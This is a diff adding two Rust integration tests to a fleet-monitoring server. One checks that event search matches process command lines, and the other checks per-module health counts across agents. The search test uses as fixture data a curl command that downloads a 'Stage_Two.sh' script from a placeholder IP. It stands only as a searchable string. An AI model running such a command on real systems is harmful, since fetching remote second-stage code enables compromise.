@@ -1,7 +1,7 @@
 //! Full agent path over real TLS: enrollment → mTLS AgentLink → ingestion →
 //! REST views; identity enforcement, renewal, config layering, updates.
 
-use ilios_core::{Event, EventCategory, MetricSample};
+use ilios_core::{Event, EventCategory, MetricSample, ProcessInfo};
 use ilios_proto::v1::*;
 use ilios_proto::{AgentLinkClient, EnrollmentClient};
 use reqwest::StatusCode;
@@ -330,6 +330,175 @@ async fn full_agent_path() {
     for x in ["agent.enroll", "agent.certificate_renew", "agent_update.publish", "agent.revoke", "module_config.upsert"] {
         assert!(actions.iter().any(|a| a == x), "missing {x}: {actions:?}");
     }
+    srv.stop().await;
+}
+
+/// `q` on the event filters also matches the process command line (projected column
+/// `process_cmdline`), including rows stored before that column existed.
+#[tokio::test]
+async fn events_search_matches_the_command_line() {
+    let Some(srv) = server!() else { return };
+    let admin = srv.admin().await;
+    let (_, sys) = admin.post("/systems", json!({ "name": "prod" })).await;
+    let a = enroll(&srv, &admin, sys["id"].as_str().unwrap(), "web-01").await;
+    let mut l = link(&srv, &a).await;
+    l.hello(HelloRequest { hello_json: hello_json() }).await.expect("hello");
+
+    let started = |name: &str, cmdline: Option<&str>| {
+        let mut e = Event::new("linux.process", EventCategory::Process, "process_started");
+        e.message = format!("{name} started");
+        e.process =
+            Some(ProcessInfo { pid: Some(4242), name: Some(name.into()), cmdline: cmdline.map(String::from), ..Default::default() });
+        e
+    };
+    const CURL: &str = "/usr/bin/curl -fsSL http://203.0.113.9/Stage_Two.sh --retry 3";
+    let curl = started("curl", Some(CURL));
+    let echo = started("bash", Some("bash -c 'echo 100%_done'"));
+    let bare = started("sshd", None);
+    let mut file = Event::new("linux.file", EventCategory::File, "file_modified");
+    file.message = "configuration changed".into();
+    let batch = EventBatch { seq: 1, events: [&curl, &echo, &bare, &file].into_iter().map(envelope).collect() };
+    assert_eq!(l.send_events(batch).await.expect("send").into_inner().accepted, 4);
+    let stored: Vec<Option<String>> = sqlx::query_scalar("SELECT process_cmdline FROM events ORDER BY process_cmdline NULLS LAST")
+        .fetch_all(&srv.state.db)
+        .await
+        .unwrap();
+    assert_eq!(stored, vec![Some(CURL.to_string()), Some("bash -c 'echo 100%_done'".to_string()), None, None]);
+
+    // ids of the events a query returns, sorted
+    let found = |query: &'static str| {
+        let admin = &admin;
+        async move {
+            let (s, b) = admin.get(&format!("/events?range=1h&{query}")).await;
+            assert_eq!(s, StatusCode::OK, "{query}: {b}");
+            let mut ids: Vec<String> = b["items"].as_array().unwrap().iter().map(|i| i["id"].as_str().unwrap().to_string()).collect();
+            ids.sort();
+            ids
+        }
+    };
+    let ids = |evs: &[&Event]| {
+        let mut v: Vec<String> = evs.iter().map(|e| e.id.to_string()).collect();
+        v.sort();
+        v
+    };
+    for round in ["projected column", "rows stored before the column existed"] {
+        // a fragment of the command line, in any case; neither the message nor the process name holds it
+        assert_eq!(found("q=stage_two").await, ids(&[&curl]), "{round}");
+        assert_eq!(found("category=process&q=--retry%203").await, ids(&[&curl]), "{round}");
+        // LIKE wildcards in the search text are literal
+        assert_eq!(found("q=100%25_done").await, ids(&[&echo]), "{round}");
+        assert_eq!(found("q=1_0%25").await, ids(&[]), "{round}");
+        // the fields searched before still match, and an event matching in two fields comes once
+        assert_eq!(found("q=curl").await, ids(&[&curl]), "{round}");
+        assert_eq!(found("q=started").await, ids(&[&curl, &echo, &bare]), "{round}");
+        assert_eq!(found("q=configuration").await, ids(&[&file]), "{round}");
+        // the other event views share the filter
+        let (_, top) = admin.get("/events/top?field=process_name&range=1h&q=stage_two").await;
+        assert_eq!(top, json!([{ "value": "curl", "count": 1 }]), "{round}");
+        let (_, hist) = admin.get("/events/histogram?range=1h&group_by=none&q=echo").await;
+        let n: i64 = hist["series"][0]["values"].as_array().unwrap().iter().map(|v| v.as_i64().unwrap()).sum();
+        assert_eq!(n, 1, "{round}: {hist}");
+        // second round: as after an upgrade, the column is empty and the command line is only in `data`
+        sqlx::query("UPDATE events SET process_cmdline = NULL").execute(&srv.state.db).await.unwrap();
+    }
+    srv.stop().await;
+}
+
+/// `GET /module-catalog` says, per module and OS, how many agents' reports read as working, limited,
+/// needing attention, not available or switched off (the rule of `agents::module_health`), so a client
+/// needs no agent's own report for the health line of a large fleet.
+#[tokio::test]
+async fn module_catalog_health_summary() {
+    let Some(srv) = server!() else { return };
+    let admin = srv.admin().await;
+    let viewer = srv.user(&admin, "vera", "viewer").await;
+    let (_, sys) = admin.post("/systems", json!({ "name": "prod" })).await;
+    let sid = sys["id"].as_str().unwrap().to_string();
+
+    let cap = |id: &str, status: &str, detail: &str, privileged: bool| json!({ "id": id, "status": status, "mechanism": "", "detail": detail, "requires_privilege": privileged });
+    let report = |id: &str, enabled: bool, caps: Vec<Value>, health: Value| {
+        json!({
+            "manifest": { "id": id, "name": id, "version": "1.0.0", "description": "test module", "kind": "agent", "platforms": [OS],
+                          "config_schema": { "type": "object" }, "default_settings": {}, "enabled_by_default": true, "capabilities": [] },
+            "enabled": enabled, "capabilities": caps, "health": health,
+        })
+    };
+    let healthy = || json!({ "state": "healthy" });
+    let app = || cap("eventlog.channel:Application", "supported", "", false);
+    let denied = "ERROR_ACCESS_DENIED: the channel ACL does not allow this account to read it";
+    // five hosts report the same module, each reading differently; the last also has a module that cannot work on its OS
+    let fleet: Vec<(&str, Value)> = vec![
+        (
+            "working",
+            json!([report("agent.eventlog", true, vec![app(), cap("eventlog.channel:Security", "supported", "", false)], healthy())]),
+        ),
+        (
+            "limited",
+            json!([report(
+                "agent.eventlog",
+                true,
+                vec![app(), cap("eventlog.channel:Sysmon", "unavailable", "Sysmon is not installed (channel not found)", false)],
+                healthy()
+            )]),
+        ),
+        (
+            "denied",
+            json!([report("agent.eventlog", true, vec![app(), cap("eventlog.channel:Security", "unavailable", denied, true)], healthy())]),
+        ),
+        ("degraded", json!([report("agent.eventlog", true, vec![app()], json!({ "state": "degraded", "detail": "subscription lost" }))])),
+        (
+            "off",
+            json!([
+                report(
+                    "agent.eventlog",
+                    false,
+                    vec![cap("eventlog.channel:Security", "unavailable", denied, true)],
+                    json!({ "state": "disabled" })
+                ),
+                report("agent.metrics", true, vec![cap("metrics.load", "unavailable", "Windows has no load average", false)], healthy()),
+            ]),
+        ),
+    ];
+    let mut ids = std::collections::HashMap::new();
+    for (name, modules) in &fleet {
+        let a = enroll(&srv, &admin, &sid, name).await;
+        let hello = json!({ "agent_version": "0.1.0", "contract_version": ilios_core::CONTRACT_VERSION, "host": host_info(name),
+                            "privilege": "full", "privilege_separated": false, "modules": modules });
+        link(&srv, &a).await.hello(HelloRequest { hello_json: serde_json::to_vec(&hello).unwrap() }).await.expect("hello");
+        ids.insert(*name, a.id);
+    }
+
+    let entry = |cat: &Value, id: &str| cat["items"].as_array().unwrap().iter().find(|e| e["manifest"]["id"] == id).cloned().unwrap();
+    let (s, cat) = viewer.get("/module-catalog").await;
+    assert_eq!((s, cat["total"].clone()), (StatusCode::OK, json!(2)), "{cat}");
+    let log = entry(&cat, "agent.eventlog");
+    assert_eq!(log["agents_reporting"], json!(5), "{log}");
+    assert_eq!(
+        log["health_summary"],
+        json!({ OS: { "agents": 5, "off": 1, "working": 1, "limited": 1, "needs_attention": 2, "not_available": 0 } }),
+        "{log}"
+    );
+    // the per-capability counts are still there, and cannot tell the two unavailable Security logs apart
+    assert_eq!(log["capability_summary"][OS]["eventlog.channel:Application"], json!({ "supported": 4 }), "{log}");
+    assert_eq!(log["capability_summary"][OS]["eventlog.channel:Security"], json!({ "supported": 1, "unavailable": 2 }), "{log}");
+    assert_eq!(
+        entry(&cat, "agent.metrics")["health_summary"],
+        json!({ OS: { "agents": 1, "off": 0, "working": 0, "limited": 0, "needs_attention": 0, "not_available": 1 } })
+    );
+
+    // the OS filter applies to the counts; a revoked agent no longer counts
+    let other = if OS == "windows" { "linux" } else { "windows" };
+    let (_, none) = admin.get(&format!("/module-catalog?os={other}")).await;
+    assert_eq!(none["total"], json!(0), "{none}");
+    let (_, same) = admin.get(&format!("/module-catalog?os={OS}")).await;
+    assert_eq!(entry(&same, "agent.eventlog")["health_summary"], log["health_summary"]);
+    let (s, _) = admin.post(&format!("/agents/{}/revoke", ids["denied"]), json!({})).await;
+    assert_eq!(s, StatusCode::OK);
+    let (_, cat) = admin.get("/module-catalog").await;
+    assert_eq!(
+        entry(&cat, "agent.eventlog")["health_summary"][OS],
+        json!({ "agents": 4, "off": 1, "working": 1, "limited": 1, "needs_attention": 1, "not_available": 0 })
+    );
     srv.stop().await;
 }
 
